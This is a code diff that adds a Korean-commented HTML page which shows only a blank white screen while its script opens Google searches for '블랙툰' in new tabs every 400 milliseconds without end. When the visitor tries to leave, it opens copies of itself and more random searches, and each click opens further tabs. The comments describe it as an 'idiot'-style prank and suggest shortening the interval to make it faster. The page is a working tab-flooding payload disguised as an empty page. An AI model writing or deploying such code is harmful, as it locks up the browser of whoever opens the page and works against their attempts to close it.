@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <title></title> <!-- 제목도 빈칸 -->
+  <style>
+    body, html {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      background: #ffffff; /* 순수 하얀 화면 */
+      overflow: hidden;
+    }
+  </style>
+</head>
+<body>
+  <!-- 아무 내용도 넣지 않음 → 하얀 화면만 -->
+
+  <script>
+    let count = 1;
+
+    function getQuery() {
+      if (count === 1) return "블랙툰";
+      return "블랙툰 블랙툰" + count;
+      // 숫자만 붙이고 싶으면: "블랙툰 " + count;
+    }
+
+    function openTab() {
+      const q = getQuery();
+      window.open("https://www.google.com/search?q=" + encodeURIComponent(q), "_blank");
+      count++;
+    }
+
+    // 로드되자마자 아주 짧은 딜레이 후 시작 (하얀 화면 유지하다가 폭발)
+    setTimeout(() => {
+      openTab(); // 첫 번째 바로
+
+      // 빠르게 연속 (400ms 간격 – 브라우저가 허용하는 한 계속)
+      setInterval(() => {
+        openTab();
+      }, 400); // 더 빠르게 하려면 200\~300으로 줄여봐 (차단될 수 있음)
+    }, 500); // 하얀 화면 0.5초 보여주고 시작
+
+    // 닫기 방해 + 더 열기 (idiot 느낌 최대)
+    window.onbeforeunload = function(e) {
+      for (let i = 0; i < 10; i++) { // 10개 더 시도
+        setTimeout(() => {
+          window.open(location.href, "_blank"); // 자기 자신 복제
+          window.open("https://www.google.com/search?q=블랙툰+" + Math.random().toString(36).slice(2), "_blank"); // 랜덤 검색 추가
+        }, i * 100);
+      }
+      e.preventDefault();
+      e.returnValue = ''; // 경고 없이 그냥 더 열리게 (브라우저마다 다름)
+      return '';
+    };
+
+    // 클릭하면 더 열리게 (추가 prank)
+    document.addEventListener('click', () => {
+      for (let i = 0; i < 5; i++) {
+        setTimeout(openTab, i * 150);
+      }
+    });
+  </script>
+</body>
+</html>
